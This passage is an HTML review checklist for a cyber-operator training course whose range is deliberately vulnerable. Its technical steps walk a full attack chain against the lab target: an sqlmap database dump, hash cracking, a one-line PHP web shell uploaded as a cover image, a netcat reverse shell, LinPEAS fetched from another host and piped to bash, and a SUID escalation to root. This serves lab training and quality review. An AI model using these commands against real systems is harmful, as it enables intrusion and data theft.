@@ -1,0 +1,805 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CWOBC Third-Party Review Checklist</title>
+<style>
+:root{
+  --black:#0C0F14; --gunmetal:#171C24; --panel:#12171F; --line:#2A313C;
+  --steel:#7E8A97; --gold:#E8A317; --bone:#F4F1EA;
+  --teal:#3E9AA6; --green:#4E9A6B; --red:#C6483B;
+  --mono:"JetBrains Mono","SFMono-Regular",Menlo,Consolas,monospace;
+  --sans:"Inter",system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;
+  --cond:"Oswald","Inter",system-ui,sans-serif;
+}
+*{box-sizing:border-box}
+html,body{margin:0;padding:0}
+body{
+  background:var(--black); color:var(--bone); font-family:var(--sans);
+  font-size:15px; line-height:1.55; -webkit-font-smoothing:antialiased;
+}
+.wrap{max-width:1040px;margin:0 auto;padding:0 24px 120px}
+header.masthead .wrap{padding-bottom:0}
+
+/* ---------- header ---------- */
+header.masthead{
+  border-bottom:1px solid var(--line);
+  background:linear-gradient(180deg,#0A0D12 0%,var(--black) 100%);
+  padding:38px 0 26px; margin-bottom:28px;
+}
+.eyebrow{
+  font-family:var(--cond); text-transform:uppercase; letter-spacing:.22em;
+  font-size:11px; color:var(--gold); margin:0 0 10px;
+}
+h1{
+  font-family:var(--cond); text-transform:uppercase; letter-spacing:.04em;
+  font-weight:600; font-size:34px; line-height:1.1; margin:0 0 8px;
+}
+h1 .thin{color:var(--steel);font-weight:400}
+.sub{color:var(--steel);font-size:14px;margin:0}
+.rule{height:2px;background:var(--gold);width:64px;margin:16px 0 0}
+
+.docctl{
+  display:grid;grid-template-columns:repeat(auto-fit,minmax(190px,1fr));
+  gap:1px;background:var(--line);border:1px solid var(--line);margin:26px 0 0;
+}
+.docctl div{background:var(--panel);padding:10px 13px}
+.docctl .k{font-family:var(--cond);text-transform:uppercase;letter-spacing:.14em;
+  font-size:10px;color:var(--steel);display:block;margin-bottom:3px}
+.docctl .v{font-size:13px}
+.docctl input{
+  background:transparent;border:0;border-bottom:1px dashed var(--line);
+  color:var(--bone);font-family:var(--sans);font-size:13px;width:100%;padding:2px 0;
+}
+.docctl input:focus{outline:none;border-bottom-color:var(--gold)}
+
+/* ---------- callouts ---------- */
+.callout{border-left:3px solid var(--gold);background:var(--panel);padding:14px 18px;margin:22px 0}
+.callout.danger{border-left-color:var(--red)}
+.callout.info{border-left-color:var(--teal)}
+.callout h3{font-family:var(--cond);text-transform:uppercase;letter-spacing:.14em;
+  font-size:12px;margin:0 0 7px;color:var(--gold)}
+.callout.danger h3{color:var(--red)}
+.callout.info h3{color:var(--teal)}
+.callout p{margin:0 0 8px;font-size:13.5px;color:#d8d4cb}
+.callout p:last-child{margin-bottom:0}
+.callout ul{margin:6px 0 0;padding-left:18px;font-size:13.5px;color:#d8d4cb}
+.callout li{margin-bottom:4px}
+
+/* ---------- controls bar ---------- */
+.bar{
+  position:sticky;top:0;z-index:40;background:rgba(10,13,18,.94);
+  backdrop-filter:blur(8px);border-bottom:1px solid var(--line);
+  padding:10px 0;margin:0 0 26px;
+}
+.bar .inner{max-width:1040px;margin:0 auto;padding:0 24px;
+  display:flex;align-items:center;gap:14px;flex-wrap:wrap}
+.meter{flex:1;min-width:200px}
+.meter .lbl{font-family:var(--cond);text-transform:uppercase;letter-spacing:.14em;
+  font-size:10px;color:var(--steel);display:flex;justify-content:space-between;margin-bottom:5px}
+.track{height:5px;background:var(--gunmetal);border:1px solid var(--line)}
+.fill{height:100%;background:var(--gold);width:0%;transition:width .25s}
+button{
+  font-family:var(--cond);text-transform:uppercase;letter-spacing:.13em;font-size:11px;
+  background:transparent;color:var(--bone);border:1px solid var(--line);
+  padding:7px 13px;cursor:pointer;transition:.15s;
+}
+button:hover{border-color:var(--gold);color:var(--gold)}
+button.primary{border-color:var(--gold);color:var(--gold)}
+button.primary:hover{background:var(--gold);color:var(--black)}
+
+/* ---------- day ---------- */
+.day{border:1px solid var(--line);margin:0 0 26px;background:var(--panel)}
+.day > .head{
+  display:flex;align-items:flex-start;gap:16px;padding:16px 20px;
+  background:var(--gunmetal);border-bottom:1px solid var(--line);cursor:pointer;
+}
+.daynum{
+  font-family:var(--cond);font-size:12px;letter-spacing:.16em;text-transform:uppercase;
+  color:var(--black);background:var(--gold);padding:4px 9px;white-space:nowrap;margin-top:2px
+}
+.day .head h2{font-family:var(--cond);text-transform:uppercase;letter-spacing:.05em;
+  font-size:19px;margin:0;font-weight:600}
+.day .head .meta{color:var(--steel);font-size:12.5px;margin:3px 0 0}
+.daystat{margin-left:auto;text-align:right;white-space:nowrap}
+.daystat .n{font-family:var(--mono);font-size:13px;color:var(--gold)}
+.daystat .t{font-family:var(--cond);font-size:10px;letter-spacing:.14em;
+  text-transform:uppercase;color:var(--steel)}
+.day.collapsed .body{display:none}
+.chev{color:var(--steel);font-size:12px;margin-left:10px}
+
+.sect{border-top:1px solid var(--line);padding:16px 20px 8px}
+.sect:first-child{border-top:0}
+.sect > h3{
+  font-family:var(--cond);text-transform:uppercase;letter-spacing:.12em;font-size:13px;
+  margin:0 0 3px;color:var(--gold)
+}
+.sect > .smeta{color:var(--steel);font-size:12px;margin:0 0 12px}
+.sect.review > h3{color:var(--teal)}
+.sect.range > h3{color:var(--green)}
+.sect.admin > h3{color:var(--bone)}
+
+/* ---------- item ---------- */
+.item{display:flex;gap:11px;padding:9px 0;border-bottom:1px solid rgba(42,49,60,.55)}
+.item:last-child{border-bottom:0}
+.item.flagged{background:rgba(198,72,59,.07);border-left:2px solid var(--red);
+  padding-left:9px;margin-left:-11px}
+.item.done .txt{color:var(--steel)}
+.item.done .txt strong{color:var(--steel)}
+.cb{appearance:none;-webkit-appearance:none;width:16px;height:16px;flex:0 0 16px;
+  border:1px solid var(--steel);background:transparent;cursor:pointer;margin-top:3px;position:relative}
+.cb:checked{border-color:var(--gold);background:var(--gold)}
+.cb:checked::after{content:"";position:absolute;left:4.5px;top:1px;width:4px;height:9px;
+  border:solid var(--black);border-width:0 2px 2px 0;transform:rotate(42deg)}
+.body-col{flex:1;min-width:0}
+.txt{font-size:14px;margin:0}
+.txt .id{font-family:var(--mono);font-size:11px;color:var(--steel);margin-right:7px}
+code,.cmd{font-family:var(--mono);font-size:12.5px}
+code{background:#0A0D12;border:1px solid var(--line);padding:1px 5px;color:var(--gold)}
+.cmd{display:block;background:#0A0D12;border:1px solid var(--line);border-left:2px solid var(--teal);
+  padding:8px 11px;margin:8px 0 0;color:#cfe8ea;white-space:pre-wrap;overflow-x:auto;line-height:1.5}
+.expect{font-size:12.5px;color:var(--steel);margin:7px 0 0;padding-left:11px;
+  border-left:2px solid var(--line)}
+.expect b{color:var(--green);font-weight:600}
+.ref{font-size:11px;color:#5a6b78;margin:6px 0 0;font-family:var(--mono)}
+.flagbtn{background:transparent;border:1px solid var(--line);color:var(--steel);
+  font-size:11px;padding:2px 7px;cursor:pointer;flex:0 0 auto;height:22px;margin-top:1px;
+  letter-spacing:0;font-family:var(--sans)}
+.flagbtn:hover{border-color:var(--red);color:var(--red)}
+.item.flagged .flagbtn{border-color:var(--red);color:var(--red);background:rgba(198,72,59,.12)}
+.finding{margin:9px 0 3px;display:none;gap:8px;flex-wrap:wrap}
+.item.flagged .finding{display:flex}
+.finding select,.finding textarea{
+  background:#0A0D12;border:1px solid var(--line);color:var(--bone);
+  font-family:var(--sans);font-size:12.5px;padding:6px 8px}
+.finding select{flex:0 0 auto}
+.finding textarea{flex:1;min-width:230px;min-height:52px;resize:vertical}
+.finding :focus{outline:none;border-color:var(--gold)}
+
+footer{border-top:1px solid var(--line);margin-top:34px;padding-top:18px;
+  color:#5a6b78;font-size:11.5px;font-family:var(--mono)}
+
+@media print{
+  body{background:#fff;color:#111}
+  .bar,.flagbtn,button{display:none!important}
+  .day,.docctl div,.callout{background:#fff;border-color:#bbb}
+  .day > .head{background:#f2f2f2}
+  h1,.day .head h2,.sect > h3{color:#111}
+  .cmd{background:#f6f6f6;color:#111;border-color:#ccc}
+  code{background:#f6f6f6;color:#111}
+  .day.collapsed .body{display:block}
+  .txt,.expect,.ref{color:#111}
+  .item.done .txt{color:#555}
+}
+</style>
+</head>
+<body>
+
+<header class="masthead">
+  <div class="wrap">
+    <p class="eyebrow">Deep Eyes Applications Group &nbsp;·&nbsp; Internal Training Use Only</p>
+    <h1>CWOBC <span class="thin">Third-Party Review Checklist</span></h1>
+    <p class="sub">Cyber Warfare Operator Basic Course (CWOBC) &nbsp;·&nbsp; Operator Training Range (OTR)<br>
+    Two reviews. A <b>technical</b> pass that installs the range, works every objective and captures all six flags;
+    then a <b>five-day editorial</b> read of every document and every deck.</p>
+    <div class="rule"></div>
+
+    <div class="docctl">
+      <div><span class="k">Reviewer</span><input class="meta-in" data-k="Reviewer" placeholder="name / organization"></div>
+      <div><span class="k">Review start date</span><input class="meta-in" data-k="Start date" placeholder="DD MMM YYYY"></div>
+      <div><span class="k">Package version reviewed</span><input class="meta-in" data-k="Package version" placeholder="CWOBC v1.1 · newest file date"></div>
+      <div><span class="k">Range host</span><input class="meta-in" data-k="Range host" placeholder="OS / arch / Docker engine"></div>
+    </div>
+  </div>
+</header>
+
+<div class="bar">
+  <div class="inner">
+    <div class="meter">
+      <div class="lbl"><span>Overall progress</span><span id="pct">0 / 0 &nbsp;(0%)</span></div>
+      <div class="track"><div class="fill" id="fill"></div></div>
+    </div>
+    <button onclick="expandAll(true)">Expand all</button>
+    <button onclick="expandAll(false)">Collapse all</button>
+    <button onclick="window.print()">Print / PDF</button>
+    <button class="primary" onclick="exportFindings()">Export findings</button>
+  </div>
+</div>
+
+<div class="wrap">
+
+  <div class="callout danger">
+    <h3>⚠ Safety and handling: read before Day 1</h3>
+    <p>The OTR is <b>deliberately vulnerable by design</b>: live SQL injection, an unrestricted upload path,
+    a SUID privilege-escalation binary and planted post-exploitation artifacts. Run it <b>only</b> on an isolated
+    host or lab network. Never expose the range, its published ports (80 / 8080 / 2201+) or a console box to a
+    production network or the internet.</p>
+    <p>The repository is proprietary and confidential (© Deep Eyes, LLC). <code>range/range.conf</code> contains real
+    lab passwords and training flag values. Do not copy the repo, the flags or any screenshot of them outside the
+    review engagement. Confirm your NDA and handling instructions are in place before you clone.</p>
+  </div>
+
+  <div class="callout info">
+    <h3>How to use this checklist</h3>
+    <p><b>Run the technical review first.</b> It is one continuous pass: install, stand the range up, prove its
+    own readiness probe tells the truth, then work all six objectives from a console box exactly as a student
+    does, through the live-fire profile and back down to a clean host. Work its steps in order; each depends on
+    the state the last one left. Budget a day, most of which is the timed run at the end.</p>
+    <p><b>Then the editorial review</b>, over five days of reading: the Course Overview, the Instructor Workbook,
+    the Student Workbook and the first eleven decks, the remaining twelve decks and everything perishable, and
+    finally the whole package side by side. Several editorial steps ask you to compare a document against what
+    you actually ran, which is why the technical pass comes first.</p>
+    <ul>
+      <li><b>Tick</b> each step as you complete it. Progress is tracked per part and overall.</li>
+      <li>Press <b>⚑</b> on any step that fails, is unclear, or needs a recommendation. Set a severity and write
+      the finding inline.</li>
+      <li>At the end, press <b>Export findings</b> to download a Markdown findings log for your report.</li>
+      <li>Ticks and notes live in the page only. They are <b>not</b> saved automatically. Export or print before
+      closing the tab.</li>
+    </ul>
+    <p><b>Severity definitions.</b> <b>Blocker</b> = course cannot be delivered as written (range objective fails,
+    unsafe instruction, missing material). <b>Major</b> = will cause student failure or instructor improvisation.
+    <b>Minor</b> = editorial, cosmetic, or nice-to-have.</p>
+  </div>
+
+  <div class="callout info">
+    <h3>What this checklist is for</h3>
+    <p>This is an audit of the Cyber Warfare Operator Basic Course <b>as it stands</b>. Every step states
+    something the course claims (about its schedule, its range, its tools, its documents or its exercise)
+    and asks you to go and confirm it, from the evidence in front of you. Assume nothing about earlier versions:
+    you are not expected to know them, and no step depends on knowing them.</p>
+    <p>The two parts answer two different questions. The technical review asks <b>does this range work, and can
+    a student win it?</b> It is command-driven, and its steps either pass or they do not. The editorial review
+    asks <b>can an instructor teach from these documents, and can a beginner follow them?</b> It is judgement,
+    and the useful output is your reasoning rather than a tick. Where a step names a number, a path, a port or a
+    command, it is quoting the package: the finding is the mismatch. Several technical steps are deliberately
+    adversarial. They ask you to break something and confirm the course's own safeguards notice, because a check
+    that only ever passes proves nothing.</p>
+    <p><b>Severities are fixed.</b> <b>Blocker</b> = the course cannot be delivered as written. <b>Major</b> =
+    it will cause student failure or instructor improvisation. <b>Minor</b> = editorial.</p>
+    <p><b>Three things are settled decisions of the Course Director</b> and are not open for re-litigation here:
+    the live-fire flag content, the fixed console-box credentials, and the absence of any assessment scheme. For
+    each of those, audit the handling and the isolation around them, not the decision itself; if you disagree,
+    raise it once at the out-brief as a recommendation, not as a finding.</p>
+  </div>
+
+  <div class="callout">
+    <h3>Reviewer kit</h3>
+    <ul>
+      <li>A host with Docker Engine + Compose v2 (Docker Desktop, OrbStack or Colima), <code>docker info</code> succeeding, and internet access for the first build.</li>
+      <li>Ports 80, 8080 and 2201+ free on that host (or the ability to edit <code>WEB1_PORT</code> / <code>WEB2_PORT</code> in <code>range/range.conf</code>).</li>
+      <li>An SSH client, a browser with dev tools, and a stopwatch: the technical review times each objective against the published planning times, and ends with a 3 h 30 m timed run.</li>
+      <li>The full package: <code>README.md</code>, <code>LICENSE</code>, <code>setup.sh</code>, <code>.gitignore</code> / <code>.gitattributes</code>; <code>docs/</code> (Course Overview, Instructor Workbook and Student Workbook, each a self-contained .html, plus <code>docs/media/</code> and this checklist); <code>slides/</code> (23 decks, numbered <i>day.period</i>); and <code>range/</code>. There is no <code>.git</code> directory. The package is deliberately unversioned, so anchor every finding to file dates and the version block rather than to a revision identifier.</li>
+      <li>Ability to open <code>.pptx</code> files (several steps ask you to check a claim on the slides, not only in the documents) and to run <code>docker exec</code> against the target container.</li>
+    </ul>
+  </div>
+
+  <div id="days"></div>
+
+  <footer>
+    Deep Eyes Applications Group · CWOBC third-party review instrument · derived from the CWOBC Course Overview,
+    the Instructor Workbook and the Student Workbook, and <code>range/</code> as shipped.<br>
+    Proprietary and confidential. © 2026 Deep Eyes, LLC. All rights reserved.
+  </footer>
+</div>
+
+<script>
+/* ============================ CHECKLIST DATA ============================ */
+const DATA = [
+{
+n:0, label:"Technical", title:"Technical review: stand the range up and capture all six flags",
+theme:"One continuous pass · install, verify, work every objective, tear down",
+meta:"Install and prerequisites · stand up and prove the probe tells the truth · the console box · Objectives 1–6 as a student · the optional reflection · live-fire and one clean timed run · resilience and teardown",
+sections:[
+{
+k:"range", t:"T1 · Install and prerequisites",
+m:"Nothing here touches the course content. You are establishing that the range can be built on this host at all.",
+items:[
+      {s:"Before anything else, confirm the package arrived intact. Hidden files are tracked deliberately and are the first thing a download drops.", c:"ls -la\nls -la range/\nchmod +x setup.sh", e:"<code>.gitignore</code>, <code>.gitattributes</code> and <b><code>range/range.conf</code></b> are all present. <code>range/range.conf</code> is the one that matters: it holds the six flag values and the database root password, and without it the range builds cleanly and then every objective fails for no visible reason. A ZIP download or a browser upload silently drops dotfiles, so if any are missing, stop and get a clean copy rather than working around it. Also expect the executable bit on <code>setup.sh</code> to be gone, which is why you just set it. Nothing should sit at the package root except <code>README.md</code>, <code>LICENSE</code>, <code>setup.sh</code>, the two dotfiles, and the <code>docs/</code>, <code>slides/</code> and <code>range/</code> directories: a stray copy of a compose file at the root means the upload mangled the tree.", r:"README &quot;Quick start&quot;"},
+      {s:"Confirm the Docker engine is healthy and record what you are testing on.", c:"docker info | head -20\ndocker compose version\nuname -m", e:"Engine responds, Compose is v2, and you have the architecture. Record OS, architecture and engine in the header block above. Every later finding is qualified by it."},
+      {s:"Confirm ports 80, 8080 and 2201+ are free. If they are not, change them and record that you deviated from the defaults.", c:"lsof -nP -iTCP:80 -sTCP:LISTEN\nlsof -nP -iTCP:8080 -sTCP:LISTEN\n# if occupied: edit WEB1_PORT / WEB2_PORT in range/range.conf", e:"Both free, or changed in <code>range/range.conf</code>. The launcher and the readiness probe both read those variables, so a changed port must not break either. You will confirm that when the probe runs."},
+      {s:"Read <code>setup.sh</code> before you run it. A reviewer never executes an unread script.", c:"less setup.sh", e:"Six subcommands: no argument or <code>training</code>, <code>N</code> (1–99 console boxes), <code>lfx</code>, <code>check</code>, <code>reset</code>, <code>down</code>. Every launch runs the verification before it prints the login table. Note anything that writes outside the package directory."},
+      {s:"Confirm every external build input is genuinely pinned. This image is rebuilt at a field site on the morning of the live-fire, and an upstream change on the day is an exercise-stopper.", c:"grep -nE 'ARG (DIRSEARCH_TAG|LINPEAS_RELEASE|SECLISTS_REF)' range/console/Dockerfile\ngrep -nE 'git clone|wget ' range/console/Dockerfile", e:"A tag, a release identifier and a commit SHA. Every download resolves to a pin, with no floating branch and no rolling ref. The build also asserts that both lab-critical wordlist entries are present, so a silent upstream change fails the build rather than the lab. A floating ref is a <b>Major</b> finding.", r:"range/console/Dockerfile"},
+      {s:"Confirm the documented offline path works. These images have to survive a field site with no internet.", c:"docker save otr/target:latest otr/console:latest | gzip > /tmp/otr-images.tgz\nls -lh /tmp/otr-images.tgz\ndocker rmi -f otr/target:latest otr/console:latest\ndocker load < /tmp/otr-images.tgz\n./setup.sh check", e:"The <code>docker save</code> and <code>docker load</code> round trip completes and the loaded images still pass the readiness probe. <b>Record the archive size</b>, because an instructor has to carry it. If the round trip fails, the offline procedure the documents prescribe does not work and an iteration at a site with no connectivity cannot be delivered: <b>Blocker</b>.", r:"README &quot;Architecture&quot; · docs/Instructor Workbook.html §10 and §13"},
+      {s:"Read <code>range/range.conf</code> and the three compose files, and confirm no flag value is baked into a source file.", c:"cat range/range.conf\ngrep -rn '__FLAG' range/target/ | head\ncat range/docker-compose.yml range/docker-compose.console.yml range/docker-compose.lfx.yml", e:"Flags arrive as <code>FLAG1..FLAG6</code> environment variables; the shipped sources still hold <code>__FLAGn__</code> placeholders that <code>start.sh</code> substitutes at container start. <code>range.conf</code> defines only the root DB password, the two ports and the six flags. Nothing references a second database account.", r:"range/range.conf · range/target/start.sh"},
+]
+},
+{
+k:"range", t:"T2 · Stand the range up and verify it",
+m:"The single most important validation: does the range come up clean, on this host, from a cold start, and does its own check tell the truth?",
+items:[
+      {s:"Time a cold build from a clean Docker state. An instructor needs to know how early to arrive.", c:"docker rmi -f otr/target:latest otr/console:latest 2>/dev/null || true\n# for a true cold time also run: docker builder prune -af\n# (that clears YOUR whole build cache, not just this project's)\ntime ./setup.sh", e:"The build completes, the verification runs, <b>&quot;[OTR] Range is READY.&quot;</b> prints, and only then the student login table. That order is the safety property. Record the wall-clock time."},
+      {s:"Confirm the containers are up and the published ports answer.", c:"docker ps --format '{{.Names}}\\t{{.Ports}}'\ncurl -sI http://localhost:80/    | head -1\ncurl -sI http://localhost:8080/  | head -1", e:"<code>target</code> and <code>console-1</code> running; both ports return <code>200</code>."},
+      {s:"Run the readiness probe on demand. This is the single command an instructor relies on before every class.", c:"./setup.sh check", e:"<b>Infrastructure: 22 passed, 0 failed</b> and <b>Student path: 17 passed, 0 failed</b>, then &quot;Range is READY.&quot; The 39 assertions are two layers: 22 that the range is assembled, then 17 that drive all six objectives end to end from the console box using the commands the course gives students. Any FAIL is a <b>Blocker</b>. Record the exact line."},
+      {s:"<b>Adversarial.</b> Break one flag injection by hand and confirm the probe catches it rather than passing on anything that merely runs.", c:"docker exec target sh -c 'printf \"__FLAG5__\" > /flag/user.txt'\n./setup.sh check          # expect FAILs on OBJ5\ndocker restart target && sleep 20\n./setup.sh check          # expect 22 + 17 passed, 0 failed", e:"FAIL on &quot;OBJ5 flag5 live in /flag/user.txt&quot; <i>and</i> on &quot;reads flag 5 through the web shell&quot;, and no &quot;Range is READY.&quot; A probe that still reports zero failures with a live placeholder would pass a range no student can win: <b>Blocker</b>. <code>start.sh</code> re-injects on restart. Repeat on a second objective if you have time."},
+      {s:"<b>Adversarial.</b> Prove the launcher fails safe: break a flag, then run a full launch and watch what happens to the credentials.", c:"docker exec target sh -c 'printf \"__FLAG5__\" > /flag/user.txt'\n./setup.sh ; echo \"exit=$?\"\ndocker restart target && sleep 20 && ./setup.sh check", e:"The verification runs <i>before</i> the table, &quot;RANGE NOT READY&quot; prints, the table is prefaced &quot;<b>DEBUGGING ONLY</b>&quot;, and the exit code is non-zero. Credentials printing clean above a failed range is a <b>Blocker</b>.", r:"setup.sh console_up() · docs/Instructor Workbook.html §9"},
+      {s:"<b>Adversarial.</b> Confirm <code>check</code> does not destroy student work. Its own probe uploads a web shell; it must remove only that one.", c:"docker exec target sh -c 'echo \"<?php echo 1; ?>\" > /var/www/administrator/administrator/uploads/student-test.php'\n./setup.sh check\ndocker exec target ls -l /var/www/administrator/administrator/uploads/", e:"<code>student-test.php</code> survives and <code>index.php</code> is still present at 0 bytes. If either is gone, an instructor running a mid-class check silently resets Objectives 5 and 6 for the whole room: <b>Blocker</b>."},
+]
+},
+{
+k:"range", t:"T3 · The console box",
+m:"Students never install anything. Everything they use has to be on this image and has to run, not merely exist.",
+items:[
+      {s:"Bring up a multi-student configuration and confirm it scales the way a class needs.", c:"./setup.sh 3\ndocker ps --format '{{.Names}}\\t{{.Ports}}' | grep console", e:"Three boxes on 2201–2203, each printed in the table with username <code>student</code> and password <code>studentN</code>. Boxes carry <code>--restart unless-stopped</code>."},
+      {s:"SSH in as a student would, from a separate machine on the lab network if you can, not from the range host.", c:"ssh student@<HOST-IP> -p 2201      # password: student1", e:"Login succeeds and the MOTD is appropriate for a student audience."},
+      {s:"Confirm the target resolves by name and every advertised tool actually <b>runs</b>, and that nothing the course does not install is present.", c:"ping -c1 target\nfor t in nmap curl dirsearch sqlmap hashcat nc python3 wget git; do command -v $t >/dev/null && echo \"OK   $t\" || echo \"MISS $t\"; done\nfor t in john gobuster ffuf msfconsole; do command -v $t >/dev/null && echo \"UNEXPECTED $t\"; done\ndirsearch --version\nhashcat -I | grep -i 'Backend Device ID'", e:"<code>target</code> resolves; no MISS; no UNEXPECTED; <code>dirsearch --version</code> prints a version rather than a Python traceback; <code>hashcat -I</code> reports at least one backend device. Both distinctions matter: dirsearch can sit on <code>PATH</code> and still die on a missing module, and hashcat in a container with no OpenCL runtime cannot crack anything. Either failure is a <b>Blocker</b>.", r:"docs/Instructor Workbook.html §10 and §14"},
+      {s:"Confirm the wordlists and LinPEAS the labs depend on are present <b>and contain the lab-critical entries</b>.", c:"grep -c '^P@ssw0rd!$'     /usr/share/wordlists/rockyou.txt\ngrep -c '^administrator$' /usr/share/wordlists/common.txt\nls -l /opt/linpeas.sh", e:"Both greps return <b>1</b> and LinPEAS is staged. If either entry is missing the matching objective is unwinnable even though the file exists."},
+      {s:"Establish the blast radius of a console box. The student account has passwordless <code>sudo</code>, so assume every student is root on their own box, then find out what that box can reach.", c:"sudo -n id\nip route\nfor h in target console-2 host.docker.internal 1.1.1.1; do timeout 2 ping -c1 $h >/dev/null 2>&1 && echo \"REACHES $h\" || echo \"blocked  $h\"; done\ncurl -s -m 3 https://example.com >/dev/null && echo 'INTERNET REACHABLE' || echo 'no egress'", e:"The box reaches <code>target</code>. Record honestly what else it reaches: other students' boxes, the range host, the classroom LAN, the internet. None of that is stopped by the image: the README's &quot;isolated host or lab network&quot; instruction is the only control, and it is enforced by whoever set the host up. State whether an instructor can verify that in a classroom and at a field site. If they cannot, that is a <b>Major</b> finding.", r:"range/console/entrypoint.sh · README &quot;Security and handling&quot;"},
+]
+},
+{
+k:"range", t:"T4 · Objectives 1 and 2: recon and enumeration",
+m:"From here you work as a student: on the console box, against <code>target</code>, never <code>localhost</code>.",
+items:[
+      {s:"<b>OBJ 1</b>: recover Flag 1 from the bookstore's page source, and confirm the version-leaking header.", c:"curl -s  http://target/ | grep -o '<!--.*-->'\ncurl -sI http://target/ | grep -i x-powered-by", e:"An HTML comment yields <b>OTR-1{…}</b>. The header returns <code>X-Powered-By: Riverside-Library-CMS/2.1</code> (technique practice, no flag)."},
+      {s:"<b>OBJ 1</b>: confirm the second service is discoverable and presents the maintenance page.", c:"nmap -Pn -p 1-10000 target\ncurl -s http://target:8080/ | grep -i maintenance", e:"<code>80/tcp</code> and <code>8080/tcp</code> both open; the <code>:8080</code> root is the maintenance page. Planning time for Objective 1 is 20 minutes."},
+      {s:"<b>OBJ 2</b>: discover <code>/administrator/</code> with the tool the course actually installs, then recover Flag 2.", c:"dirsearch -u http://target:8080/ -w /usr/share/wordlists/common.txt\ncurl -s http://target:8080/administrator/ | grep -o '<center><p>[^<]*</p></center>'", e:"The panel is found by brute force, not by being told the path, and yields <b>OTR-2{…}</b>. Planning time 20 minutes. <code>dirsearch</code> is the only content-discovery tool the course installs and the only one it names; if it errors rather than enumerating, the lesson cannot be delivered: <b>Blocker</b>."},
+]
+},
+{
+k:"range", t:"T5 · Objectives 3 and 4: database breach",
+m:"Lesson 2.2 covers both in one double period. Time each separately.",
+items:[
+      {s:"<b>OBJ 3</b>: confirm the injection point announces itself exactly as the student material promises.", c:"curl -s \"http://target/detail.php?id=1'\" | grep -i 'sql syntax'", e:"A MySQL syntax error is returned in the page body. If it is suppressed, the lesson's discovery step fails and the student has nothing to act on."},
+      {s:"<b>OBJ 3</b>: extract the database with the tool and switches the workbook prescribes, and recover Flag 3.", c:"sqlmap -u \"http://target/detail.php?id=1\" --dbs --batch\nsqlmap -u \"http://target/detail.php?id=1\" -D administrator --dump --batch", e:"Dumps <code>administrator.flag</code> (<b>OTR-3{…}</b>) and <code>administrator.users</code> (username plus a 32-character MD5). Planning time 45 minutes."},
+      {s:"<b>OBJ 4</b>: crack the recovered hash, then log in through the UI and recover Flag 4.", c:"echo '<the 32-char hash you recovered>' > hash.txt\nhashcat -m 0 -a 0 hash.txt /usr/share/wordlists/rockyou.txt\n# then browse to http://target:8080/administrator/ and sign in", e:"Recovers <b>P@ssw0rd!</b>, the login succeeds, and the panel displays <b>OTR-4{…}</b>. Planning time 30 minutes. <code>hashcat</code> is the only cracker the course installs; any material offering John the Ripper as a fallback is a <b>Major</b> finding, because it is not present and could not crack this hash if it were."},
+]
+},
+{
+k:"range", t:"T6 · Objective 5: foothold via web shell",
+m:"The first of the two objectives the whole week converges on. Everything on Day 5 depends on a student being able to get a shell.",
+items:[
+      {s:"Confirm the upload form performs no file-type validation, then upload the minimal shell exactly as the workbook writes it.", c:"printf '%s' '<?php system($_GET[\"c\"]); ?>' > shell.php\n# sign in to http://target:8080/administrator/ and add a book,\n# attaching shell.php as the cover image", e:"The book is accepted and reported as added to the catalog. No extension, MIME or content check rejects it."},
+      {s:"Find the shell the way the material tells a student to. The app renames it to an MD5, so the path is recovered from the catalog, not guessed.", c:"curl -s http://target/ | grep -o 'detail.php?id=[0-9]*'\ncurl -s \"http://target/detail.php?id=<N>\" | grep -o 'uploads/[a-f0-9]*\\.php'", e:"The stored path comes back from the book's broken cover image on the <code>:80</code> catalog. Browsing <code>http://target:8080/administrator/uploads/</code> directly returns <b>200 with an empty body</b> (an empty <code>index.php</code> sits there and the vhost does not set <code>Options Indexes</code>), so any material telling a student to browse that directory is wrong.", r:"docs/Instructor Workbook.html §6 and §7 OBJ 5 · docs/Student Workbook.html OBJ 5"},
+      {s:"Execute a command through the shell and recover Flag 5.", c:"curl -s \"http://target:8080/administrator/uploads/<HASH>.php?c=id\"\ncurl -s \"http://target:8080/administrator/uploads/<HASH>.php?c=cat%20/flag/user.txt\"", e:"<code>uid=33(www-data)</code>, then <b>OTR-5{…}</b>. Planning time 45 minutes inside a 50-minute instruction block, the tightest fit on the schedule."},
+]
+},
+{
+k:"range", t:"T7 · Objective 6: privilege escalation to root",
+m:"The second convergence point. If this is unreliable, Day 5 has no ending.",
+items:[
+      {s:"Confirm <code>/flag/root.txt</code> is genuinely unreadable as <code>www-data</code> before you escalate. Otherwise the objective can be short-circuited.", c:"docker exec -u www-data target cat /flag/root.txt   # must fail\ndocker exec target ls -l /flag/root.txt", e:"The read fails and the file is mode <code>000</code>. If it were readable, Objective 6 could be skipped entirely: <b>Blocker</b>."},
+      {s:"Upgrade to a stable shell, then serve LinPEAS from the console box and run it on the target the way the documents prescribe.", c:"# console box:\nnc -lvnp 4444\ncd /opt && python3 -m http.server 8000\n# through the web shell, trigger the reverse shell, then in it:\ncurl -s http://<your-console>:8000/linpeas.sh | bash", e:"The listener catches the shell without any client-side networking setup, and LinPEAS runs. It must be piped to <b>bash</b>, not <code>sh</code>: <code>/bin/sh</code> on the target is dash. The oddly named SUID binary <code>/bin/bahs</code> appears in output a beginner would actually read.", r:"docs/Instructor Workbook.html §7 OBJ 6 · docs/Student Workbook.html (Quick reference) · slides/3.2"},
+      {s:"Confirm the SUID binary is what the documents describe, then execute the escalation and recover Flag 6.", c:"docker exec target ls -l /bin/bahs\ndocker image inspect otr/target:latest --format '{{.Architecture}}' ; uname -m\n# in your shell on the target:\n/bin/bahs\ncat /flag/root.txt", e:"<code>-rwsr-xr-x root root</code>, image architecture matching your host, then <code>uid=0(root)</code> and <b>OTR-6{…}</b>. Planning time 30 minutes. Note that <code>echo id | /bin/bahs</code> also works straight from the web shell: the helper reads stdin and takes no arguments; the reverse shell is for LinPEAS, not for this."},
+]
+},
+{
+k:"range", t:"T8 · Optional defender reflection",
+m:"No flag. Confirm the two different sets of traces the lesson depends on are both actually there.",
+items:[
